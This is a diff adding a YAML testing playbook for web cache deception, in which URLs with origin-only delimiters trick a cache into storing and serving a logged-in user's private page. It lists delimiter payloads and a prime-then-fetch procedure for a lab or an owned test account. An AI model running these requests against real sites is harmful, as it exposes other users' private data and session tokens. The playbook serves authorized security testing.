@@ -1,0 +1,141 @@
+schema_version: "1.1.0"
+id: web-cache-deception-delimiter
+title: "Web cache deception via a delimiter only the origin understands"
+summary: >
+  A cache that stores responses by URL pattern (a static extension or a /static/ prefix)
+  and an origin that treats some character as a path delimiter can disagree about the same
+  URL: to the origin /account;x.css is /account (a private, per-user page); to the cache it
+  is a .css file. If a logged-in victim loads that URL, the cache stores their private
+  response and serves it to anyone. Delimiters differ by stack (";" in Spring/Tomcat, an
+  encoded "#" or "?", a null byte, "." with format suffixes in Rails), so find the origin's
+  delimiters empirically instead of guessing.
+category: web-appsec
+tags: [web-cache-deception, cache, cdn, path-confusion, parser-differential, session]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when responses pass through a cache that stores static-looking URLs, and the
+    site serves per-user content (account pages, API keys, tokens) to logged-in sessions.
+  required_signals:
+    - web.cache.present
+    - web.cache.caches_by_extension
+    - auth.session.established
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: session_cookie
+    type: token
+    external: true
+    description: A logged-in session of a test account you own (it plays the victim).
+  - name: sensitive_path
+    type: string
+    description: A per-user response with something worth stealing (e.g. /api/account).
+  - name: delimiter
+    type: string
+    description: A character the origin treats as the end of the path and the cache does not.
+
+workflow_start: confirm-cache
+steps:
+  - id: confirm-cache
+    intent: >
+      Confirm a cache and learn its signals: request a static asset twice and watch
+      X-Cache / CF-Cache-Status / Age / X-Cache-Status move from MISS to HIT.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/static/<asset> twice   expect: MISS then HIT (or Age increasing)"
+    pivots:
+      on_completion: [map-cache-rules]
+
+  - id: map-cache-rules
+    intent: >
+      Learn what the cache stores: does a NEW static-looking URL (fresh cache-buster) get a
+      HIT on its second request even when the origin returns a non-static response?
+      Try extensions (.css .js .png .ico .woff2) and prefixes (/static/ /assets/).
+    impact: read_only
+    payloads:
+      - "GET /static/cb-<random>.css twice (also /api/cb-<random>.css)   HIT on the second = rule by URL"
+    pivots:
+      on_completion: [find-sensitive-response]
+
+  - id: find-sensitive-response
+    intent: >
+      Find a per-user response worth stealing with your test session: account or profile
+      pages, API keys, CSRF or session tokens, PII. Note it is private (Cache-Control
+      no-store/private): the attack works when the cache ignores that for URL-matched rules.
+    impact: read_only
+    consumes: [session_cookie]
+    captures:
+      - name: sensitive_path
+        from: derived
+    pivots:
+      on_completion: [delimiter-discovery]
+
+  - id: delimiter-discovery
+    intent: >
+      Find characters the ORIGIN ignores after: request sensitive_path + <char> + "foo"
+      with your session. Same content as sensitive_path = an origin delimiter. Also try the
+      plain path-confusion form (sensitive_path/foo.css), which works when the origin
+      ignores trailing segments.
+    impact: read_only
+    consumes: [sensitive_path, session_cookie]
+    payloads:
+      - "{{sensitive_path}};foo   {{sensitive_path}}%3Bfoo   {{sensitive_path}}%23foo   {{sensitive_path}}%3Ffoo   {{sensitive_path}}%00foo   {{sensitive_path}}.foo   {{sensitive_path}}!foo"
+      - "Path confusion: {{sensitive_path}}/foo.css   (origins that route /account/anything to /account)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "the same private content as sensitive_path itself"
+        confidence: high
+    captures:
+      - name: delimiter
+        from: derived
+    pivots:
+      on_success: [prime-and-fetch]
+      on_failure: [done-negative]
+
+  - id: prime-and-fetch
+    intent: >
+      Build sensitive_path + delimiter + <fresh buster>.css. Load it ONCE with the test
+      session (the "victim"), then fetch it from a clean client with no cookies. A HIT with
+      the private content is the finding. Use a fresh buster every attempt; in a real
+      attack the victim loads the URL (link, image tag), so test only with accounts you own.
+    impact: state_changing
+    consumes: [sensitive_path, delimiter, session_cookie]
+    payloads:
+      - "GET {{sensitive_path}}{{delimiter}}wcd-<random>.css   Cookie: {{session_cookie}}   (prime)"
+      - "GET {{sensitive_path}}{{delimiter}}wcd-<random>.css   no cookies   expect: HIT + private data"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "cache HIT, served without credentials, containing the test account's private data"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a private response is cacheable through a delimiter or path confusion.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the cache honours no-store/private, keys on the origin's view, or no origin
+      delimiter exists. Reach it only after every delimiter candidate was tried.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/web-cache-deception-delimiter.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "Omer Gil, Web Cache Deception Attack (Black Hat USA 2017)"
+  - "Martin Doyhenard, Gotta cache 'em all: bending the rules of web cache exploitation (Black Hat USA 2024)"
+  - "CWE-524 (Use of Cache Containing Sensitive Information), CWE-436"
